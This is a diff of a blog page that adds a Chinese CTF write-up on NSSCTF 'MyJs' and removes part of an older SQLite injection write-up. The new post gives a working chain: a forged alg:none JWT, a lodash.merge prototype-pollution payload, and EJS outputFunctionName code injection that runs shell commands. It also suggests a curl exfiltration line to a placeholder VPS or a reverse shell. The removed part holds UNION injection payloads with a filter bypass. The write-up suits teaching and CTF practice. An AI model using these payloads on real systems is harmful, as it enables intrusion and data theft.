@@ -4240,6 +4240,238 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-12-09 00:00:00+00:00">2026-12-09</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="category/%E5%8E%9F%E5%9E%8B%E9%93%BE%E6%B1%A1%E6%9F%93/" class="md-meta__link">原型链污染</a>, 
+              <a href="category/web/" class="md-meta__link">Web</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 4 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="nssctf-2nd-myjs-writeup"><a class="toclink" href="nssctf-myjs/">[NSSCTF 2<sup>nd</sup>] MyJs — Writeup</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：Web — JWT 伪造 + 原型链污染（lodash.merge）+ EJS 模板注入</p>
+<p><strong>题目地址</strong>：NSSCTF 动态实例 <code>http://node4.anna.nssnode.cn:22081/</code>（已过期）</p>
+<p><strong>Flag</strong>：<code>NSSCTF{e9a0f623-c276-49df-9e72-b9e4ac485ae6}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="nssctf-myjs/#_1">题目概述</a></h3>
+<p>一个登录页，三个字段：<code>username</code>、<code>password</code>、<code>token</code>。页面底部有一行注释 <code>&lt;!-- /source --&gt;</code>，访问 <code>/source</code> 直接返回整份 Node 源码。</p>
+<p>源码里有三层东西可以打：</p>
+<ol>
+<li><code>/login</code> 用 JWT 验身份，而验签的密钥是从 token 自己的 <code>secretid</code> 字段里取的；</li>
+<li><code>/update</code> 用 <code>lodash.merge</code> 合并请求体，但只允许用户名 <code>nss</code>；</li>
+<li>页面用 EJS 渲染，<code>outputFunctionName</code> 会被拼进编译出来的函数体。</li>
+</ol>
+<p>三层串起来：伪造成 <code>nss</code> 的 token → 进 <code>/update</code> → 污染 <code>Object.prototype.outputFunctionName</code> → 下一次渲染执行命令。</p>
+<hr />
+<h3 id="_2"><a class="toclink" href="nssctf-myjs/#_2">解题过程</a></h3>
+<h4 id="step-1-globalsecrets"><a class="toclink" href="nssctf-myjs/#step-1-globalsecrets">Step 1：注册一个账号，让 <code>global.secrets</code> 里有一条密钥</a></h4>
+<p>先在 <code>/register</code> 注册任意用户（比如 <code>testuser</code> / <code>testpass</code>），页面会直接把 token 打出来：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>Token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzZWNyZXRpZCI6MiwidXNlcm5hbWUiOiJ0ZXN0dXNlciIsInBhc3N3b3JkIjoidGVzdHBhc3MiLCJpYXQiOjE3OTY4MTUyMDJ9....
+</span></code></pre></div>
+<p>把中间那段 base64 解开能看到 <code>{"secretid":2,"username":"testuser",...}</code>。</p>
+<p>这一步不是可有可无：后面 <code>secretid</code> 的绕过依赖 <code>global.secrets</code> 非空，空数组时 <code>[] &lt; 0</code> 不成立，检查会直接失败。</p>
+<h4 id="step-2-login-jwt"><a class="toclink" href="nssctf-myjs/#step-2-login-jwt">Step 2：读 <code>/login</code>，找出 JWT 校验的三个问题</a></h4>
+<div class="language-js highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="kd">const</span><span class="w"> </span><span class="nx">sid</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">JSON</span><span class="p">.</span><span class="nx">parse</span><span class="p">(</span><span class="nx">Buffer</span><span class="p">.</span><span class="kr">from</span><span class="p">(</span><span class="nx">token</span><span class="p">.</span><span class="nx">split</span><span class="p">(</span><span class="s1">'.'</span><span class="p">)[</span><span class="mf">1</span><span class="p">],</span><span class="w"> </span><span class="s1">'base64'</span><span class="p">).</span><span class="nx">toString</span><span class="p">()).</span><span class="nx">secretid</span><span class="p">;</span>
+</span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a>
+</span><span id="__span-1-3"><a id="__codelineno-1-3" name="__codelineno-1-3" href="#__codelineno-1-3"></a><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">sid</span><span class="w"> </span><span class="o">===</span><span class="w"> </span><span class="kc">undefined</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="nx">sid</span><span class="w"> </span><span class="o">===</span><span class="w"> </span><span class="kc">null</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="o">!</span><span class="p">(</span><span class="nx">sid</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="nb">global</span><span class="p">.</span><span class="nx">secrets</span><span class="p">.</span><span class="nx">length</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="nx">sid</span><span class="w"> </span><span class="o">&gt;=</span><span class="w"> </span><span class="mf">0</span><span class="p">))</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-1-4"><a id="__codelineno-1-4" name="__codelineno-1-4" href="#__codelineno-1-4"></a><span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="nx">res</span><span class="p">.</span><span class="nx">render</span><span class="p">(</span><span class="s1">'login.ejs'</span><span class="p">,</span><span class="w"> </span><span class="p">{</span><span class="nx">msg</span><span class="o">:</span><span class="w"> </span><span class="s1">'login error.'</span><span class="p">});</span>
+</span><span id="__span-1-5"><a id="__codelineno-1-5" name="__codelineno-1-5" href="#__codelineno-1-5"></a><span class="p">}</span>
+</span><span id="__span-1-6"><a id="__codelineno-1-6" name="__codelineno-1-6" href="#__codelineno-1-6"></a><span class="kd">const</span><span class="w"> </span><span class="nx">secret</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">global</span><span class="p">.</span><span class="nx">secrets</span><span class="p">[</span><span class="nx">sid</span><span class="p">];</span>
+</span><span id="__span-1-7"><a id="__codelineno-1-7" name="__codelineno-1-7" href="#__codelineno-1-7"></a><span class="kd">const</span><span class="w"> </span><span class="nx">user</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">jwt</span><span class="p">.</span><span class="nx">verify</span><span class="p">(</span><span class="nx">token</span><span class="p">,</span><span class="w"> </span><span class="nx">secret</span><span class="p">,</span><span class="w"> </span><span class="p">{</span><span class="nx">algorithm</span><span class="o">:</span><span class="w"> </span><span class="s2">"HS256"</span><span class="p">});</span>
+</span><span id="__span-1-8"><a id="__codelineno-1-8" name="__codelineno-1-8" href="#__codelineno-1-8"></a><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">username</span><span class="w"> </span><span class="o">===</span><span class="w"> </span><span class="nx">user</span><span class="p">.</span><span class="nx">username</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="nx">password</span><span class="w"> </span><span class="o">===</span><span class="w"> </span><span class="nx">user</span><span class="p">.</span><span class="nx">password</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-1-9"><a id="__codelineno-1-9" name="__codelineno-1-9" href="#__codelineno-1-9"></a><span class="w">    </span><span class="nx">req</span><span class="p">.</span><span class="nx">session</span><span class="p">.</span><span class="nx">data</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="nx">username</span><span class="o">:</span><span class="w"> </span><span class="nx">username</span><span class="p">,</span><span class="w"> </span><span class="nx">count</span><span class="o">:</span><span class="w"> </span><span class="mf">0</span><span class="p">};</span>
+</span><span id="__span-1-10"><a id="__codelineno-1-10" name="__codelineno-1-10" href="#__codelineno-1-10"></a><span class="w">    </span><span class="nx">res</span><span class="p">.</span><span class="nx">redirect</span><span class="p">(</span><span class="s1">'/home'</span><span class="p">);</span>
+</span><span id="__span-1-11"><a id="__codelineno-1-11" name="__codelineno-1-11" href="#__codelineno-1-11"></a><span class="p">}</span>
+</span></code></pre></div>
+<p>问题一：<code>secretid</code> 是 token 里的字段，服务端无条件信任，等于让用户自己挑一把钥匙。</p>
+<p>问题二：范围检查用弱比较。传 <code>secretid: []</code> 时：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a>[] === undefined   false
+</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a>[] === null        false
+</span><span id="__span-2-3"><a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a>[] &lt; 2             0 &lt; 2  → true
+</span><span id="__span-2-4"><a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a>[] &gt;= 0            0 &gt;= 0 → true
+</span></code></pre></div>
+<p>检查全过。而 <code>global.secrets[[]]</code> 等价于 <code>global.secrets[""]</code>，取到的是 <code>undefined</code>——密钥被“取空”了。</p>
+<p>问题三：<code>jwt.verify</code> 的选项写成了 <code>algorithm</code>，而 jsonwebtoken 认的是 <code>algorithms</code>（数组）。这一个字母的差别等于没限制算法；密钥为 <code>undefined</code> 时，<code>alg: none</code> 的 token（没有签名）就能通过验签。</p>
+<h4 id="step-3-alg-none-token-nss"><a class="toclink" href="nssctf-myjs/#step-3-alg-none-token-nss">Step 3：伪造 <code>alg: none</code> 的 token，登录成 <code>nss</code></a></h4>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">json</span><span class="o">,</span><span class="w"> </span><span class="nn">base64</span>
+</span><span id="__span-3-2"><a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a>
+</span><span id="__span-3-3"><a id="__codelineno-3-3" name="__codelineno-3-3" href="#__codelineno-3-3"></a><span class="k">def</span><span class="w"> </span><span class="nf">b64</span><span class="p">(</span><span class="n">o</span><span class="p">):</span>
+</span><span id="__span-3-4"><a id="__codelineno-3-4" name="__codelineno-3-4" href="#__codelineno-3-4"></a>    <span class="k">return</span> <span class="n">base64</span><span class="o">.</span><span class="n">urlsafe_b64encode</span><span class="p">(</span><span class="n">json</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">o</span><span class="p">,</span> <span class="n">separators</span><span class="o">=</span><span class="p">(</span><span class="s2">","</span><span class="p">,</span> <span class="s2">":"</span><span class="p">))</span><span class="o">.</span><span class="n">encode</span><span class="p">())</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span><span class="o">.</span><span class="n">rstrip</span><span class="p">(</span><span class="s2">"="</span><span class="p">)</span>
+</span><span id="__span-3-5"><a id="__codelineno-3-5" name="__codelineno-3-5" href="#__codelineno-3-5"></a>
+</span><span id="__span-3-6"><a id="__codelineno-3-6" name="__codelineno-3-6" href="#__codelineno-3-6"></a><span class="n">tok</span> <span class="o">=</span> <span class="n">b64</span><span class="p">({</span><span class="s2">"alg"</span><span class="p">:</span> <span class="s2">"none"</span><span class="p">,</span> <span class="s2">"typ"</span><span class="p">:</span> <span class="s2">"JWT"</span><span class="p">})</span> <span class="o">+</span> <span class="s2">"."</span> <span class="o">+</span> \
+</span><span id="__span-3-7"><a id="__codelineno-3-7" name="__codelineno-3-7" href="#__codelineno-3-7"></a>      <span class="n">b64</span><span class="p">({</span><span class="s2">"secretid"</span><span class="p">:</span> <span class="p">[],</span> <span class="s2">"username"</span><span class="p">:</span> <span class="s2">"nss"</span><span class="p">,</span> <span class="s2">"password"</span><span class="p">:</span> <span class="s2">"x"</span><span class="p">})</span> <span class="o">+</span> <span class="s2">"."</span>
+</span></code></pre></div>
+<p>然后带 <code>username=nss&amp;password=x&amp;token=...</code> 去 POST <code>/login</code>。响应会跳到 <code>/home</code>，页面标题变成 Homepage——说明 <code>req.session.data.username</code> 已经是 <code>nss</code> 了。</p>
+<p>判断：<code>sid</code> 取到 <code>undefined</code> 之后没有报错，<code>jwt.verify</code> 直接放行了 none 签名，payload 里的 <code>nss</code> 被当成合法身份。</p>
+<h4 id="step-4"><a class="toclink" href="nssctf-myjs/#step-4">Step 4：普通账号走不通</a></h4>
+<p>如果不伪造，正常注册的账号登录后去 <code>/update</code>，源码里第一道门就会拦：</p>
+<div class="language-js highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="nx">req</span><span class="p">.</span><span class="nx">session</span><span class="p">.</span><span class="nx">data</span><span class="p">.</span><span class="nx">username</span><span class="w"> </span><span class="o">!==</span><span class="w"> </span><span class="s1">'nss'</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a><span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="nx">res</span><span class="p">.</span><span class="nx">render</span><span class="p">(</span><span class="s1">'home.ejs'</span><span class="p">,</span><span class="w"> </span><span class="p">{...,</span><span class="w"> </span><span class="nx">msg</span><span class="o">:</span><span class="w"> </span><span class="s1">'U cant change uid'</span><span class="p">})</span>
+</span><span id="__span-4-3"><a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a><span class="p">}</span>
+</span></code></pre></div>
+<p>而 <code>/register</code> 又明确写了 <code>if (!username || username == 'nss')</code>，不允许注册 <code>nss</code>。所以正常路径是一条死路：<strong>注册不了 nss，非 nss 又进不了 /update</strong>。Step 3 的伪造就是专门用来跨过这道门的。</p>
+<h4 id="step-5-update-lodashmerge"><a class="toclink" href="nssctf-myjs/#step-5-update-lodashmerge">Step 5：用 <code>/update</code> 的 <code>lodash.merge</code> 污染原型</a></h4>
+<div class="language-js highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="kd">let</span><span class="w"> </span><span class="nx">data</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">req</span><span class="p">.</span><span class="nx">session</span><span class="p">.</span><span class="nx">data</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="p">{};</span>
+</span><span id="__span-5-2"><a id="__codelineno-5-2" name="__codelineno-5-2" href="#__codelineno-5-2"></a><span class="nx">req</span><span class="p">.</span><span class="nx">session</span><span class="p">.</span><span class="nx">data</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">lodash</span><span class="p">.</span><span class="nx">merge</span><span class="p">(</span><span class="nx">data</span><span class="p">,</span><span class="w"> </span><span class="nx">req</span><span class="p">.</span><span class="nx">body</span><span class="p">);</span>
+</span><span id="__span-5-3"><a id="__codelineno-5-3" name="__codelineno-5-3" href="#__codelineno-5-3"></a><span class="nx">console</span><span class="p">.</span><span class="nx">log</span><span class="p">(</span><span class="nx">req</span><span class="p">.</span><span class="nx">session</span><span class="p">.</span><span class="nx">data</span><span class="p">.</span><span class="nx">outputFunctionName</span><span class="p">);</span>
+</span><span id="__span-5-4"><a id="__codelineno-5-4" name="__codelineno-5-4" href="#__codelineno-5-4"></a><span class="nx">res</span><span class="p">.</span><span class="nx">redirect</span><span class="p">(</span><span class="s1">'/home'</span><span class="p">);</span>
+</span></code></pre></div>
+<p><code>lodash.merge</code> 会递归合并请求体。传 <code>constructor.prototype</code> 时，合并目标被一路带进 <code>Object.prototype</code>，<code>outputFunctionName</code> 就挂到全局原型上了。</p>
+<p>源码里那行 <code>console.log(req.session.data.outputFunctionName)</code> 是出题人留下的提示——它在告诉你该污染哪个键。</p>
+<h4 id="step-6ejs"><a class="toclink" href="nssctf-myjs/#step-6ejs">Step 6：EJS 渲染时执行，把结果写进静态目录读回来</a></h4>
+<p>EJS 编译模板时会生成一行：</p>
+<div class="language-js highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="kd">var</span><span class="w"> </span><span class="o">&lt;</span><span class="nx">outputFunctionName</span><span class="o">&gt;</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">__append</span><span class="p">;</span>
+</span></code></pre></div>
+<p>把 <code>outputFunctionName</code> 写成 <code>x; 任意JS; s</code>，这一行就变成：</p>
+<div class="language-js highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="kd">var</span><span class="w"> </span><span class="nx">x</span><span class="p">;</span><span class="w"> </span><span class="nx">任意JS</span><span class="p">;</span><span class="w"> </span><span class="nx">s</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">__append</span><span class="p">;</span>
+</span></code></pre></div>
+<p><code>var x;</code> 是合法声明，中间的 JS 是独立语句，<code>s = __append</code> 负责收尾。所以 <code>/update</code> 之后的 302 一跳回 <code>/home</code>，渲染时命令就执行了。</p>
+<p><code>/update</code> 的 payload：</p>
+<div class="language-json highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="p">{</span>
+</span><span id="__span-8-2"><a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a><span class="w">  </span><span class="nt">"constructor"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-8-3"><a id="__codelineno-8-3" name="__codelineno-8-3" href="#__codelineno-8-3"></a><span class="w">    </span><span class="nt">"prototype"</span><span class="p">:</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-8-4"><a id="__codelineno-8-4" name="__codelineno-8-4" href="#__codelineno-8-4"></a><span class="w">      </span><span class="nt">"outputFunctionName"</span><span class="p">:</span><span class="w"> </span><span class="s2">"x;process.mainModule.require('fs').writeFileSync('static/o.txt',process.mainModule.require('child_process').execSync('env'));s"</span>
+</span><span id="__span-8-5"><a id="__codelineno-8-5" name="__codelineno-8-5" href="#__codelineno-8-5"></a><span class="w">    </span><span class="p">}</span>
+</span><span id="__span-8-6"><a id="__codelineno-8-6" name="__codelineno-8-6" href="#__codelineno-8-6"></a><span class="w">  </span><span class="p">}</span>
+</span><span id="__span-8-7"><a id="__codelineno-8-7" name="__codelineno-8-7" href="#__codelineno-8-7"></a><span class="p">}</span>
+</span></code></pre></div>
+<p>注意执行环境里没有 <code>require</code>：模板是 <code>new Function</code> 编译出来的，只能走 <code>process.mainModule.require(...)</code>。</p>
+<p>然后把写出来的文件读回来：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a>GET /static/o.txt
+</span></code></pre></div>
+<p>里面有一行：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a>FLAG=NSSCTF{e9a0f623-c276-49df-9e72-b9e4ac485ae6}
+</span></code></pre></div>
+<p>判断：flag 不在 <code>/flag</code>（<code>cat</code> 会报 <code>No such file or directory</code>），而是放在环境变量里。这一步用“写静态文件再读”代替了带外，不需要 VPS；如果目标写不了文件，再换成 <code>curl http://&lt;VPS&gt;/?f=$FLAG</code> 或反弹 shell。</p>
+<h4 id="step-7"><a class="toclink" href="nssctf-myjs/#step-7">Step 7：踩的坑</a></h4>
+<p><strong>① 命令非零退出，整个渲染就 500</strong></p>
+<p>第一次把命令写成 <code>cat /flag; cat /flag.txt</code>，两个文件都不存在，<code>execSync</code> 抛异常，页面 500，文件也没写出来。判断：<code>execSync</code> 只在退出码为 0 时返回输出，否则抛错。命令末尾加 <code>|| true</code> 才稳。</p>
+<p><strong>② 污染是进程级的，而且会“反噬”</strong></p>
+<p><code>outputFunctionName</code> 一旦挂到 <code>Object.prototype</code>，之后所有 EJS 渲染（包括 <code>/login</code>、错误页）都会执行那段代码。payload 一旦写错，整站就 500，只能重启实例。所以调试时先用一条不会出错的命令（比如 <code>env</code>）。</p>
+<p><strong>③ 每次 <code>/update</code> 的 302 就已经触发一次</strong></p>
+<p>不用再手动访问 <code>/home</code>，跟随后端重定向的那一步就是触发点。</p>
+<hr />
+<h3 id="_3"><a class="toclink" href="nssctf-myjs/#_3">解题思路总结</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>/source 拿到源码 → 三层：JWT 校验 / lodash.merge / EJS
+</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>  → 先注册一条账号，让 global.secrets 非空
+</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a>    → 读 /login：secretid 弱比较 + secret 取到 undefined + algorithm 选项名写错
+</span><span id="__span-11-4"><a id="__codelineno-11-4" name="__codelineno-11-4" href="#__codelineno-11-4"></a>      → 伪造 alg:none、secretid=[]、username=nss 的 token
+</span><span id="__span-11-5"><a id="__codelineno-11-5" name="__codelineno-11-5" href="#__codelineno-11-5"></a>        → 登录成 nss（/update 只对它开放）
+</span><span id="__span-11-6"><a id="__codelineno-11-6" name="__codelineno-11-6" href="#__codelineno-11-6"></a>          → /update 用 constructor.prototype 污染 outputFunctionName
+</span><span id="__span-11-7"><a id="__codelineno-11-7" name="__codelineno-11-7" href="#__codelineno-11-7"></a>            → 302 回 /home 时 EJS 编译执行
+</span><span id="__span-11-8"><a id="__codelineno-11-8" name="__codelineno-11-8" href="#__codelineno-11-8"></a>              → 把 env 写进 static 再读回，拿到 FLAG
+</span></code></pre></div>
+<h4 id="_4"><a class="toclink" href="nssctf-myjs/#_4">漏洞原理</a></h4>
+<p><strong>1. 为什么 <code>secretid: []</code> 能过检查</strong></p>
+<p>JavaScript 里 <code>[]</code> 转成数字是 <code>0</code>，而 <code>[]</code> 和数字比较时走的就是这条转换。同时 <code>global.secrets[[]]</code> 会把数组转成字符串 <code>""</code>，取到一个不存在的下标，结果是 <code>undefined</code>。于是“用合法下标取密钥”变成了“取一把空密钥”。</p>
+<p><strong>2. 为什么 <code>alg: none</code> 能过验签</strong></p>
+<p><code>jwt.verify</code> 的选项名是 <code>algorithms</code>（复数、数组），代码写的是 <code>algorithm</code>，被忽略。没有算法白名单时，jsonwebtoken 在密钥为 <code>undefined</code> 的情况下接受了 <code>none</code>——签名段为空也照样通过。</p>
+<table>
+<thead>
+<tr>
+<th>代码写的</th>
+<th>库认的</th>
+<th>效果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>{algorithm: "HS256"}</code></td>
+<td><code>{algorithms: ["HS256"]}</code></td>
+<td>没限制算法，none 可用</td>
+</tr>
+<tr>
+<td><code>secret = global.secrets[sid]</code></td>
+<td>期望字符串密钥</td>
+<td>可以变成 <code>undefined</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>3. 为什么 <code>constructor.prototype</code> 能污染</strong></p>
+<p><code>merge</code> 只按字符串比较 key，拦 <code>__proto__</code> 拦不住 <code>constructor</code>：<code>'constructor' in {}</code> 为 <code>true</code>，递归目标从普通对象变成 <code>Object</code> 构造函数，再变成 <code>Object.prototype</code>。</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>key = constructor   target = session.data        'constructor' in {} → true
+</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>  key = prototype   target = Object（构造函数）   'prototype' in Object → true
+</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a>    key = outputFunctionName  target = Object.prototype → 写入全局
+</span></code></pre></div>
+<p><strong>4. 为什么 <code>outputFunctionName</code> 会执行</strong></p>
+<p>EJS 把它当作“输出函数的函数名”，直接拼进生成的源码：</p>
+<div class="language-js highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="kd">var</span><span class="w"> </span><span class="o">&lt;</span><span class="nx">outputFunctionName</span><span class="o">&gt;</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">__append</span><span class="p">;</span>
+</span></code></pre></div>
+<p>名字里塞分号就能提前闭合这条语句，后面的 JS 变成独立语句被执行。EJS 3.1.7 之后会校验它是不是合法标识符，这题能打说明版本较老。</p>
+<h4 id="_5"><a class="toclink" href="nssctf-myjs/#_5">关键知识点</a></h4>
+<table>
+<thead>
+<tr>
+<th>知识点</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/source</code> 泄露</td>
+<td>登录页注释里的路由，直接返回整份服务端源码</td>
+</tr>
+<tr>
+<td>JWT none 算法</td>
+<td>服务端没限制算法且密钥为空时，无签名 token 可通过</td>
+</tr>
+<tr>
+<td>弱比较</td>
+<td><code>[] == 0</code>、<code>[] &lt; 2</code>、<code>[] &gt;= 0</code> 都成立，数组能绕过数值范围检查</td>
+</tr>
+<tr>
+<td>数组当对象键</td>
+<td><code>obj[[]]</code> 等价于 <code>obj[""]</code>，取到 <code>undefined</code></td>
+</tr>
+<tr>
+<td>lodash.merge</td>
+<td>递归合并 + <code>constructor.prototype</code> 键 → 全局原型污染</td>
+</tr>
+<tr>
+<td>EJS <code>outputFunctionName</code></td>
+<td>拼进 <code>var &lt;name&gt; = __append;</code>，可注入 JS（老版本）</td>
+</tr>
+<tr>
+<td><code>process.mainModule.require</code></td>
+<td>模板函数没有 <code>require</code>，要用主模块间接加载</td>
+</tr>
+<tr>
+<td>无回显取结果</td>
+<td>写静态目录再读回；或 <code>curl</code> 到自己的 VPS</td>
+</tr>
+<tr>
+<td>flag 位置</td>
+<td>环境变量 <code>FLAG</code>，不是 <code>/flag</code> 文件</td>
+</tr>
+</tbody>
+</table>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-12-08 18:30:00+00:00">2026-12-08</time></li>
         
           <li class="md-meta__item">
@@ -5745,179 +5977,6 @@
 <p><strong>token 有有效期</strong>，改签时最好把 <code>iat</code>/<code>exp</code> 更新到当前时间，否则改完还是过期。</p>
 <p><strong>④ <code>__proto__</code> 拼错</strong></p>
 <p>是<strong>两个下划线</strong>：<code>__proto__</code>。写成 <code>__potor__</code> 之类的，服务端只会把它当成一个普通字段，什么都不会发生。</p>
-</details>
-    
-    
-  </div>
-</article>
-      
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-21 23:00:00+00:00">2026-11-21</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="category/sql%E6%B3%A8%E5%85%A5/" class="md-meta__link">SQL注入</a>, 
-              <a href="category/web/" class="md-meta__link">Web</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="bcactf-2024-michaelsoft-gring-tab"><a class="toclink" href="bcactf2024-michaelsoft-gring/">[BCACTF 2024] Michaelsoft Gring — 空格被过滤，就用 Tab</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：SQLite 联合查询注入 — 空格绕过</p>
-<p><strong>Flag</strong>：<code>bcactf{59L_1n1ECTeD_026821}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="bcactf2024-michaelsoft-gring/#_1">题目概述</a></h3>
-<p><strong>题目直接告诉你是 sqlite。</strong>这省掉了一大半判断成本——<strong>不用再去猜 <code>information_schema</code> 还是 <code>sqlite_master</code>。</strong></p>
-<hr />
-<h3 id="_2"><a class="toclink" href="bcactf2024-michaelsoft-gring/#_2">解题过程</a></h3>
-<h4 id="step-1"><a class="toclink" href="bcactf2024-michaelsoft-gring/#step-1">Step 1：确认注入点</a></h4>
-<p><strong>搜索框输入单引号 <code>'</code>，报错。注入点确认。</strong></p>
-<h4 id="step-2"><a class="toclink" href="bcactf2024-michaelsoft-gring/#step-2">Step 2：空格被过滤了</a></h4>
-<p><strong>正常 payload 里的空格全被吃掉，SQL 拼不起来。</strong></p>
-<p><strong>常见的替代方案有三种，但这里只有一种能用：</strong></p>
-<table>
-<thead>
-<tr>
-<th>替代写法</th>
-<th>能不能用</th>
-<th>原因</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>/**/</code>（注释当空格）</td>
-<td>❌</td>
-<td><strong><code>/</code> 在 URL 里会被当成路径分隔符</strong>，服务器直接致命错误</td>
-</tr>
-<tr>
-<td><code>%20</code></td>
-<td>❌</td>
-<td>就是空格本体，一样被过滤</td>
-</tr>
-<tr>
-<td><strong><code>%09</code>（Tab）</strong></td>
-<td>✅</td>
-<td><strong>Tab 在 SQL 里和空格等价，且不在过滤名单里</strong></td>
-</tr>
-</tbody>
-</table>
-<p><strong>所以后面所有 payload 里的空格都写成 <code>%09</code>。</strong></p>
-<h4 id="step-3"><a class="toclink" href="bcactf2024-michaelsoft-gring/#step-3">Step 3：确定列数</a></h4>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="mi">1</span><span class="err">'</span><span class="w"> </span><span class="k">UNION</span><span class="w"> </span><span class="k">SELECT</span><span class="w"> </span><span class="mi">1</span><span class="c1">-- </span>
-</span></code></pre></div>
-<p><strong>URL 编码后：</strong></p>
